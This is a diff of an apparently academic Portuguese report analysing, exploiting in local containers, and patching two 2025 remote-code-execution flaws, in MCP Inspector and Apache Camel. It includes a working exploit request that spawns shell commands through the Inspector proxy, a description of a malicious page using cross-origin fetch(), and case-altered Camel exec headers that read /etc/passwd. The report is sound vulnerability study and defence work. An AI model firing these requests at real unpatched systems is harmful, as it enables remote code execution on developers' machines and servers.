@@ -24,18 +24,18 @@ fontsize: 11pt
 
 ## Resumo
 
-Este trabalho estuda, explora e corrige duas vulnerabilidades de 2025, ambas levando a
-execução remota de código (RCE), mas por mecanismos distintos:
+Neste trabalho escolhemos duas vulnerabilidades de 2025 que, apesar de levarem ao mesmo
+resultado final (execução remota de código), chegam lá por caminhos bem diferentes. A
+primeira é a CVE-2025-49596, no MCP Inspector (versões anteriores a 0.14.1): o proxy local
+da ferramenta aceita comandos de qualquer origem, sem autenticação, e por isso qualquer página
+web pode disparar a execução contra ele — foi essa a que usamos na demonstração ao vivo. A
+segunda é a CVE-2025-27636, no Apache Camel: o filtro que deveria bloquear headers internos do
+framework foi implementado com uma comparação sensível a maiúsculas/minúsculas, então um header
+com o case "errado" passa batido e acaba controlando o componente `exec`.
 
-- **CVE-2025-49596**: RCE não-autenticado na ferramenta **MCP Inspector** (`< 0.14.1`),
-  disparável por uma página web qualquer contra o proxy local. É a vulnerabilidade da
-  demonstração ao vivo.
-- **CVE-2025-27636**: RCE no **Apache Camel** por bypass do filtro de headers devido a uma
-  comparação case-sensitive, permitindo injetar headers de controle do componente `exec`.
-
-Todo o ambiente roda em containers isolados, com portas publicadas apenas em `127.0.0.1`. Os
-"payloads" apenas escrevem provas inócuas (`id`, `hostname`, leitura local de `/etc/passwd`)
-dentro dos containers.
+Todo o ambiente foi montado em containers Docker isolados, com as portas publicadas apenas em
+`127.0.0.1`, e os payloads usados como prova se limitam a comandos inócuos (`id`, `hostname`,
+leitura de `/etc/passwd` dentro do próprio container).
 
 ---
 
@@ -49,80 +49,68 @@ dentro dos containers.
 | Classe | CWE-306 (Missing Authentication for Critical Function) + CORS/DNS-rebinding |
 | CVSS (NVD) | 9.4 (crítico) |
 
-MCP Inspector é a ferramenta oficial de desenvolvimento do Model Context Protocol (MCP):
-serve para inspecionar e testar servidores MCP localmente. Tem dois componentes: cliente (nas
-versões CLI, TUI e Web) e proxy. A vulnerabilidade em questão afeta o cliente Web.
+O MCP Inspector é a ferramenta oficial para inspecionar e testar servidores MCP (Model
+Context Protocol) localmente. Ele é dividido em dois componentes: um cliente, que tem versões
+CLI, TUI e Web, e um proxy. A vulnerabilidade que estudamos afeta justamente o cliente Web.
 
 ## 1.1 Usando o serviço da maneira esperada
 
-Os dois componentes do MCP inspector, nesse caso, são:
+No nosso caso, os dois componentes relevantes são a UI web, em `http://localhost:6274`, e o
+proxy (um servidor Express) em `http://localhost:6277`. Esse proxy existe porque o navegador
+não consegue falar diretamente com a maioria dos servidores MCP; é ele quem recebe o pedido da
+UI, sobe o processo do servidor MCP e intermedia a comunicação entre os dois lados.
 
-- **Cliente (UI web)** em `http://localhost:6274`;
-- **Proxy** (servidor Express) em `http://localhost:6277`, que fica entre a UI e os servidores
-  MCP. O navegador, onde a UI roda, é um ambiente incapaz de se comunicar diretamente com a
-  maioria dos servidores MCP. O proxy cumpre essa função: é ele quem executa o comando do
-  servidor e faz a ponte com a UI. Resumindo: o proxy, nesse caso, é uma ponte de protocolo.
-
-O fluxo de execução legítimo é mais ou menos o seguinte:
-
-1. O desenvolvedor roda npx @modelcontextprotocol/inspector na própria máquina, o que abre a UI web local;
-2. Na interface, ele digita o comando do servidor MCP que quer testar. Exemplo:
-```uvx mcp-server-git --repository ./meu-repo```;
-3. A UI envia esse comando ao proxy local;
-4. O proxy inicia o processo do servidor MCP, estabelecendo comunicação via stdio;
-5. A partir daí, o Inspector troca mensagens JSON-RPC com o servidor: lista as tools disponíveis,
-os resources, os prompts, e permite ao desenvolvedor chamar cada tool manualmente para ver a resposta.
+O fluxo normal de uso é mais ou menos assim: o desenvolvedor roda `npx
+@modelcontextprotocol/inspector` na própria máquina, o que abre a UI web localmente; na
+interface, digita o comando do servidor MCP que quer testar (por exemplo, `uvx mcp-server-git
+--repository ./meu-repo`); a UI envia esse comando ao proxy; o proxy sobe o processo do servidor
+MCP e estabelece comunicação via stdio; a partir daí o Inspector troca mensagens JSON-RPC com o
+servidor, listando tools, resources e prompts, e deixa o desenvolvedor chamar cada tool
+manualmente para ver a resposta.
 
 ## 1.2 Vulnerabilidade e análise de causa-raiz
 
-Antes da correção, qualquer entidade pode chamar o proxy, não apenas a UI, como é esperado no passo 3
-do fluxo ilustrado acima. Não havia qualquer validação da requisição, o que fazia com que o proxy
-aceitasse qualquer requisição que chegasse em `localhost:6277`.
+O problema é que, antes da correção, não existia nenhuma verificação de quem estava chamando o
+proxy. Qualquer requisição que chegasse em `localhost:6277` era aceita, não só as que vinham da
+própria UI (passo 3 do fluxo acima).
 
-Sabendo disso, uma página web maliciosa, hospedando JavaScript (possivelmente obfuscado), poderia
-disparar requisições para localhost:6277. O proxy do Inspector, sem exigir nenhum token ou autenticação,
-aceita uma requisição do tipo `GET /sse?transportType=stdio&command=id`. Daí, o proxy spawna um processo
-executando literalmente o comando recebido na query string. Conclusão: RCE; podemos executar qualquer
-processo com as mesmas permissões do usuário que rodava o MCP Inspector.
+Isso quer dizer que uma página web qualquer, com um pouco de JavaScript embutido, consegue
+disparar uma requisição para `localhost:6277` sem que a vítima perceba. Sem token, sem
+autenticação de nenhum tipo, o proxy aceita algo como `GET
+/sse?transportType=stdio&command=id` e, a partir daí, sobe um processo executando literalmente o
+comando recebido na query string. O resultado é RCE: é possível executar qualquer processo com as
+mesmas permissões do usuário que estava com o Inspector aberto.
 
-### Os culpados, no código-fonte do MCP Inspector
+### Onde está o problema no código do MCP Inspector
 
-Essa vulnerabilidade está relacionada a uma combinação de falhas na implementação do servidor do
-MCP Inspector. Ao analisar o arquivo `server/src/index.ts`, na versão 0.14.0, identificamos três
-aspectos importantes para compreender como um atacante pode executar comandos arbitrários na
-máquina em que o Inspector está sendo executado.
+Olhando o arquivo `server/src/index.ts` da versão 0.14.0, dá para separar a causa em três
+partes que, juntas, formam a cadeia de exploração.
 
-(a) Ausência de restrição quanto à origem das requisições:
+Primeiro, não há restrição de origem nas requisições:
 
 ```ts
 const app = express();
 app.use(cors());  // responde Access-Control-Allow-Origin: *
 ```
 
-A chamada `cors()` habilita o compartilhamento de recursos entre diferentes origens (Cross-Origin
-Resource Sharing, CORS), sem estabelecer uma lista de origens autorizadas. Na prática, isso
-permite que páginas hospedadas em outros domínios façam requisições ao servidor, sujeitas às
-demais restrições impostas pelo navegador.
+A chamada `cors()` é usada sem nenhuma lista de origens autorizadas, o que na prática deixa
+páginas de qualquer domínio fazerem requisições ao servidor (dentro, claro, das outras
+restrições que o navegador impõe).
 
-(b) Endpoints acessíveis sem autenticação
+Segundo, os endpoints relevantes não exigem autenticação:
 
 ```ts
 app.get("/stdio", async (req, res) => { ... createTransport(req) ... });  // linha 273
 app.get("/sse",   async (req, res) => { ... createTransport(req) ... });  // linha 323
 ```
 
-O problema é que essas rotas não possuem middleware de autenticação: qualquer cliente capaz
-de acessá-las pode solicitar a criação de um transporte, sem precisar apresentar credenciais.
+Não há middleware algum checando credenciais nessas rotas: basta conseguir acessá-las para pedir
+a criação de um transporte. E como são requisições GET, o CORS as trata como "simples", sem
+exigir um preflight — o que facilita ainda mais a exploração a partir de uma página maliciosa,
+já que o navegador manda a requisição direto, sem checagem prévia.
 
-Além disso, por serem requisições GET consideradas simples pelo mecanismo CORS, elas não
-exigem uma requisição preliminar (preflight). Isso facilita a exploração a partir de uma
-página web maliciosa: o navegador pode enviar a requisição ao Inspector sem antes realizar
-essa verificação.
-
-(c) Execução de comandos fornecidos pela requisição
-
-O aspecto mais crítico está na função `createTransport`, responsável por estabelecer a
-comunicação com o servidor MCP solicitado. No caso do transporte stdio, encontramos:
+Terceiro, e mais grave: a função responsável por criar o transporte executa o que vier na
+requisição. No caso do transporte stdio:
 
 ```ts
 if (transportType === "stdio") {
@@ -135,31 +123,26 @@ if (transportType === "stdio") {
 }
 ```
 
-Observe que tanto o comando quanto seus argumentos são obtidos diretamente dos
-parâmetros da requisição HTTP (`query.command` e `query.args`). Portanto, quem
-faz a requisição pode escolher qual programa será executado e quais argumentos
-serão passados a ele.
-
-A chamada `transport.start()` inicia o processo correspondente no sistema operacional.
-Assim, ao conseguir enviar uma requisição apropriada para o endpoint /stdio, um
-atacante pode induzir o Inspector a executar um comando arbitrário na máquina hospedeira.
+Tanto `command` quanto `args` vêm direto dos parâmetros da requisição HTTP, sem nenhum
+tratamento. Quem monta a requisição decide qual programa roda e com quais argumentos; a chamada
+`transport.start()` só executa o que foi pedido. Juntando os três pontos, basta uma requisição
+bem formada no endpoint `/stdio` (ou `/sse`) para que o Inspector rode qualquer comando na
+máquina onde está instalado.
 
 ## 1.3 Exploração
 
-A requisição mínima é apenas:
+A requisição mínima para disparar o problema é:
 
 ```
 GET http://127.0.0.1:6277/sse?transportType=stdio&command=sh&args=-c%20"id%20>%20/evidence/proof.txt"
 ```
 
-Implementamos duas formas de explorar o erro.
+Testamos duas formas de exploração. A primeira, `exploit.sh`, usa curl direto contra o proxy e
+serve para provar o núcleo do RCE isoladamente. A segunda é mais parecida com um cenário real:
+uma página `attacker/index.html` com um `exploit.js` que a vítima só precisa abrir — o script
+dispara um `fetch()` cross-origin contra o proxy sem que nada na tela indique isso.
 
-1. **`exploit.sh` (curl):** prova o núcleo do RCE direto no proxy.
-2. **`attacker/index.html` + `exploit.js` (navegador):** algo mais próximo da vida real:
-   a vítima só abre uma página aparentemente inofensiva, mas contendo JavaScript malicioso;
-   o JS dispara um `fetch()` cross-origin ao proxy.
-
-Saída do `exploit.sh` e log do proxy no mesmo instante:
+Esta é a saída do `exploit.sh`, junto com o que o proxy respondeu no mesmo instante:
 
 ```
 $ ./exploit.sh
@@ -174,37 +157,41 @@ uid=0(root) gid=0(root) groups=0(root)
 f69945363089
 ```
 
-Replicando fielmente o `fetch()` do navegador (GET com `Origin: http://localhost:8080`), o
-proxy respondeu 200, devolveu `Access-Control-Allow-Origin: *` e criou o `proof.txt`. Ou
-seja, basta visitar a página para o comando rodar.
+Ao reproduzir o mesmo `fetch()` que o navegador faria (GET com `Origin:
+http://localhost:8080`), o proxy respondeu 200, devolveu `Access-Control-Allow-Origin: *` e
+criou o `proof.txt` normalmente. Na prática, basta a vítima visitar a página para o comando
+rodar — não precisa clicar em nada.
 
 ## 1.4 Workarounds paliativos (antes do patch)
 
-Mapeiam 1:1 para as camadas que o patch oficializou; o ideal é combinar os três:
+Enquanto a versão corrigida não é adotada, três medidas cobrem boa parte do problema (e,
+não por coincidência, mapeiam quase 1:1 para o que o patch oficial acabou fazendo): restringir o
+bind a loopback (`HOST=127.0.0.1 npx @modelcontextprotocol/inspector`, publicando portas só em
+`127.0.0.1`, como fizemos no nosso compose) — isso tira o alvo do alcance da rede local, mas não
+protege contra o ataque feito pelo próprio navegador da vítima; colocar uma allowlist de
+`Origin` num reverse proxy na frente da porta 6277 (por exemplo, em nginx, `if ($http_origin !~
+"^http://(localhost|127\.0\.0\.1):6274$") { return 403; }`), que bloqueia requisições vindas de
+sites maliciosos, já que o navegador sempre envia o `Origin` da página atacante; e exigir um
+segredo compartilhado via header `Authorization` no proxy.
 
-- Bind só em loopback: `HOST=127.0.0.1 npx @modelcontextprotocol/inspector` (e publicar
-  portas apenas em `127.0.0.1`, como no nosso compose). Não protege do ataque pelo próprio
-  navegador da vítima, mas tira o alvo da LAN.
-- Allowlist de `Origin` num reverse proxy à frente do 6277 (ex.: nginx `if ($http_origin !~
-  "^http://(localhost|127\.0\.0\.1):6274$") { return 403; }`). Bloqueia requisições vindas
-  de sites maliciosos (o navegador envia o Origin da página atacante).
-- Segredo compartilhado (header `Authorization` exigido no proxy).
+Além dessas três, vale também não deixar o Inspector aberto em background sem necessidade, rodar
+o processo sem privilégios elevados e manter um firewall local ativo — nenhuma delas corrige a
+causa raiz, mas reduzem o estrago se a vulnerabilidade for explorada.
 
-Além disso, há outras medidas paliativas que não corrigem o problema, mas evitam maiores
-estragos para o caso de vulnerabilidades como essa serem exploradas. Algumas delas são:
-não deixar o Inspector ligado em background, rodar sem privilégios e manter firewall local.
+## 1.5 Correção definitiva (commit 50df0e1, lançado em 0.14.1)
 
-## 1.5 Correção definitiva (commit 50df0e1 → 0.14.1)
-
-Três correções em `server/src/index.ts`:
+O patch muda três coisas em `server/src/index.ts`. A primeira é o bind passar a ser local por
+padrão:
 
 ```diff
-# (1) bind local por padrão
 -const server = app.listen(PORT);
 +const HOST = process.env.HOST || '127.0.0.1';
 +const server = app.listen(PORT, HOST);
+```
 
-# (2) token de sessão obrigatório
+A segunda introduz um token de sessão obrigatório:
+
+```diff
 +const sessionToken = randomBytes(32).toString('hex');
 +const authMiddleware = (req, res, next) => {
 +  if (authDisabled) return next();
@@ -213,8 +200,11 @@ Três correções em `server/src/index.ts`:
 +  // ...comparação com crypto.timingSafeEqual(providedToken, sessionToken)...
 +  next();
 +};
+```
 
-# (3) validação de Origin (anti-DNS-rebinding)
+E a terceira adiciona validação de `Origin`, como proteção contra DNS rebinding:
+
+```diff
 +const originValidationMiddleware = (req, res, next) => {
 +  const allowed = [`http://localhost:6274`, `http://127.0.0.1:6274`];
 +  if (req.headers.origin && !allowed.includes(req.headers.origin)) {
@@ -227,9 +217,10 @@ Três correções em `server/src/index.ts`:
 +app.get("/sse", originValidationMiddleware, authMiddleware, async (req, res) => { ... });
 ```
 
-Aplicado a `/mcp`, `/stdio`, `/sse`, `/message` e `/config`. Verificado (alvo 0.14.1): o
-mesmo `curl` sem token recebe **401 Unauthorized**; o mesmo `fetch()` do navegador (origem
-`localhost:8080`) recebe **403 Forbidden - invalid origin**; nenhum `proof.txt` é criado.
+Essas três camadas são aplicadas em `/mcp`, `/stdio`, `/sse`, `/message` e `/config`. Testamos
+contra a versão 0.14.1: o mesmo `curl` sem token agora recebe 401 Unauthorized, o mesmo
+`fetch()` feito a partir de `localhost:8080` recebe 403 Forbidden - invalid origin, e nenhum
+`proof.txt` é criado em nenhum dos dois casos.
 
 ---
 
@@ -237,32 +228,35 @@ mesmo `curl` sem token recebe **401 Unauthorized**; o mesmo `fetch()` do navegad
 
 ## 2.1 O serviço
 
-O **Apache Camel** é um framework de integração: *rotas* ligam uma entrada (`from`) a
-processadores/saídas (`to`) via componentes. Componentes **HTTP** (platform-http, camel-http,
-jetty, netty-http, servlet…) recebem requisições externas; o componente **`exec`** executa
-programas locais, configuráveis por **headers do exchange** (`CamelExecCommandExecutable`,
-`CamelExecCommandArgs`, …). Para o cliente externo não injetar esses headers internos, os
-componentes HTTP aplicam o **`DefaultHeaderFilterStrategy`**, que remove headers começando com
-`Camel`/`org.apache.camel`. **Esse filtro é a fronteira de segurança.**
+O Apache Camel é um framework de integração em que rotas ligam uma entrada (`from`) a
+processadores ou saídas (`to`) através de componentes. Componentes HTTP (platform-http,
+camel-http, jetty, netty-http, servlet, entre outros) recebem requisições externas, e o
+componente `exec` executa programas locais — configuráveis por headers do exchange, como
+`CamelExecCommandExecutable` e `CamelExecCommandArgs`. Para que um cliente externo não consiga
+injetar esses headers internos diretamente, os componentes HTTP aplicam o
+`DefaultHeaderFilterStrategy`, que deveria remover qualquer header começando com `Camel` ou
+`org.apache.camel`. É esse filtro que, na prática, funciona como a fronteira de segurança entre
+o que vem de fora e o que o Camel usa internamente.
 
 | | |
 |---|---|
 | Produto | Apache Camel (`camel-support`) |
 | Versões afetadas | 3.10.0–3.22.3, 4.8.0–4.8.4, 4.10.0–4.10.1 |
 | Correção | 3.22.4 / 4.8.5 / 4.10.2 (commit `781491b`) |
-| Relacionada | **CVE-2025-29891** (mesma causa, via query/form params) |
+| Relacionada | CVE-2025-29891 (mesma causa, via query/form params) |
 
 ## 2.2 Análise de causa-raiz (no código-fonte)
 
-Arquivo **`DefaultHeaderFilterStrategy.java`**. O padrão de filtro é declarado
-case-insensitive…
+O problema está no arquivo `DefaultHeaderFilterStrategy.java`. O padrão usado para reconhecer
+headers do Camel é declarado como case-insensitive:
 
 ```java
 public static final Pattern CAMEL_FILTER_PATTERN
         = Pattern.compile("(?i)(Camel|org\\.apache\\.camel)[.a-zA-z0-9]*");  // (?i) = ignore case
 ```
 
-…mas um **atalho de performance** em `tryPattern` ignora o `(?i)` e compara case-sensitive:
+Só que existe um atalho de performance em `tryPattern` que ignora esse `(?i)` e faz a
+comparação de forma sensível a maiúsculas:
 
 ```java
 if (pattern == CAMEL_FILTER_PATTERN) {
@@ -273,14 +267,16 @@ if (pattern == CAMEL_FILTER_PATTERN) {
 } else if (pattern.matcher(headerName).matches()) { return true; }
 ```
 
-Um header `CAmelExecCommandExecutable` (segundo caractere maiúsculo) não casa com `Camel` nem
-`camel` → **não é filtrado**. E como os headers do `Message` vivem num `CaseInsensitiveMap`, o
-componente `exec` ainda o resolve como `CamelExecCommandExecutable` e **sobrescreve o executável**.
+Um header escrito como `CAmelExecCommandExecutable`, com o segundo caractere em maiúscula, não
+bate nem com `Camel` nem com `camel`, então não é filtrado. O detalhe é que os headers da
+`Message` vivem num `CaseInsensitiveMap`, e por isso o componente `exec` continua resolvendo esse
+mesmo header como `CamelExecCommandExecutable` e usando seu valor para sobrescrever o executável
+a ser chamado. Em outras palavras, o filtro trata o case como relevante, mas quem consome o
+header depois trata o case como irrelevante — e é exatamente nessa discrepância entre as duas
+etapas que mora o bypass: um header com o case "torto" passa pelo filtro e, mesmo assim, ainda é
+entendido do jeito que o atacante quer pelo componente `exec`.
 
-> **Discrepância fatal:** o *filtro* é case-sensitive, mas o *consumo* é case-insensitive. Case
-> torto passa pelo filtro e ainda é entendido pelo consumidor.
-
-O caminho HTTP é afetado porque sua estratégia roda em modo lowerCase:
+O caminho HTTP é afetado porque sua estratégia de filtro roda em modo lowerCase:
 
 ```java
 public class PlatformHttpHeaderFilterStrategy extends DefaultHeaderFilterStrategy {
@@ -290,8 +286,8 @@ public class PlatformHttpHeaderFilterStrategy extends DefaultHeaderFilterStrateg
 
 ## 2.3 Exploração
 
-Rota mínima: `from("platform-http:/run").to("exec:echo?args=rota-configurou-echo-benigno")`.
-**Evidência capturada (Camel 4.8.4)** — saída real do `poc.sh`:
+Montamos uma rota mínima para testar: `from("platform-http:/run").to("exec:echo?args=rota-configurou-echo-benigno")`.
+Esta é a evidência capturada contra o Camel 4.8.4, saída real do `poc.sh`:
 
 ```
 [2] 'CamelExecCommandExecutable: id'  (case canônico)             -> rota-configurou-echo-benigno   (FILTRADO)
@@ -299,23 +295,27 @@ Rota mínima: `from("platform-http:/run").to("exec:echo?args=rota-configurou-ech
 [4] 'CAmelExecCommandExecutable: cat' + '...Args: /etc/passwd'    -> root:x:0:0:root:/root:/bin/bash ...
 ```
 
-O caso [2] (case canônico) é barrado; os casos [3]/[4] (case torto) **executam o comando do
-atacante** — o bypass → RCE.
+No caso [2], com o case canônico, o header é barrado e a rota só executa o `echo` que ela mesma
+configurou. Já nos casos [3] e [4], com o case alterado, o header passa pelo filtro e o comando
+do atacante é executado de fato — esse é o bypass que resulta em RCE.
 
-**CVE-2025-29891 (relacionada).** Mesma causa-raiz, outra porta de entrada: componentes HTTP que
-mapeiam **parâmetros de query/form** para headers permitem `?CAmelExecCommandExecutable=...`
-direto na URL, alcançando o mesmo sink. O mesmo commit corrige ambas.
+Vale registrar a CVE-2025-29891, que tem a mesma causa-raiz mas chega por outra porta: alguns
+componentes HTTP mapeiam parâmetros de query ou de formulário diretamente para headers, então um
+simples `?CAmelExecCommandExecutable=...` na URL alcança o mesmo sink sem nem precisar manipular
+headers manualmente. O mesmo commit corrige as duas vulnerabilidades de uma vez.
 
 ## 2.4 Workarounds paliativos
 
-- **Correção definitiva:** atualizar para 3.22.4 / 4.8.5 / 4.10.2+.
-- **Não expor componentes sensíveis** (`exec`, SpEL, etc.) diretamente atrás de HTTP.
-- Logo após o `from`, aplicar `removeHeaders("Camel*")` ou uma **allowlist explícita** dos
-  headers aceitos; filtrar também parâmetros de query (cobre a CVE-2025-29891).
+A correção definitiva é atualizar para 3.22.4, 4.8.5 ou 4.10.2 (dependendo da série usada). Até
+lá, o mais importante é não expor componentes sensíveis como `exec` ou SpEL diretamente atrás de
+endpoints HTTP. Também ajuda aplicar, logo após o `from`, um `removeHeaders("Camel*")` ou montar
+uma allowlist explícita dos headers aceitos — e, para cobrir também a CVE-2025-29891, filtrar da
+mesma forma os parâmetros de query.
 
 ## 2.5 Correção definitiva (commit 781491b)
 
-O patch restaura o case-insensitive no caminho `lowerCase`:
+O patch resolve o problema restaurando o comportamento case-insensitive dentro do próprio
+atalho, quando o modo `lowerCase` está ativo:
 
 ```diff
  if (pattern == CAMEL_FILTER_PATTERN) {
@@ -330,20 +330,25 @@ O patch restaura o case-insensitive no caminho `lowerCase`:
  } else if (pattern.matcher(headerName).matches()) { return true; }
 ```
 
-Agora `CAmelExecCommandExecutable` → `camelexeccommandexecutable` → casa com `camel` → é
-filtrado. A mesma correção vai para `evalFilterMatch`. **Verificado (Camel 4.8.5):** o mesmo
-ataque [3]/[4] passa a retornar o `echo` benigno — neutralizado.
+Com essa mudança, `CAmelExecCommandExecutable` é convertido para minúsculas
+(`camelexeccommandexecutable`), bate com o prefixo `camel` e passa a ser filtrado normalmente. A
+mesma correção foi replicada em `evalFilterMatch`. Testamos contra o Camel 4.8.5 e confirmamos
+que o mesmo ataque dos casos [3] e [4] volta a cair no comportamento esperado: a rota só retorna
+o `echo` benigno, sem executar nada do atacante.
 
 ---
 
 # Créditos e referências
 
-- **CVE-2025-49596:** advisory GHSA-7f8r-222p-6f5g (`modelcontextprotocol/inspector`);
-  divulgação/pesquisa original **Oligo Security** (relatório público "MCP Inspector RCE", 2025);
-  patch commit `50df0e1ec488f3983740b4d28d2a968f12eb8979`.
-- **CVE-2025-27636 / CVE-2025-29891:** advisories oficiais do Apache Camel; patch commit
-  `781491b446921341f87a13824be4f7b5063776fc` (CAMEL-21828, Claus Ibsen).
-- Trechos de código citados das versões vulneráveis (`inspector@0.14.0`, `camel-4.10.1`/`4.8.4`)
-  e dos diffs dos patches.
-- Os PoCs (página atacante, `exploit.sh`, `poc.sh`, rota Camel) foram escritos pelo grupo a
-  partir dessas fontes.
+Para a CVE-2025-49596, usamos como base o advisory GHSA-7f8r-222p-6f5g do repositório
+`modelcontextprotocol/inspector`, a divulgação original feita pela Oligo Security (relatório
+público "MCP Inspector RCE", 2025) e o commit de correção
+`50df0e1ec488f3983740b4d28d2a968f12eb8979`.
+
+Para a CVE-2025-27636 e a CVE-2025-29891, usamos os advisories oficiais do Apache Camel e o
+commit de correção `781491b446921341f87a13824be4f7b5063776fc` (CAMEL-21828, de Claus Ibsen).
+
+Os trechos de código citados vêm das versões vulneráveis (`inspector@0.14.0`,
+`camel-4.10.1`/`4.8.4`) e dos diffs dos respectivos patches. Os PoCs — página atacante,
+`exploit.sh`, `poc.sh` e a rota de teste do Camel — foram escritos pelo grupo a partir dessas
+fontes.
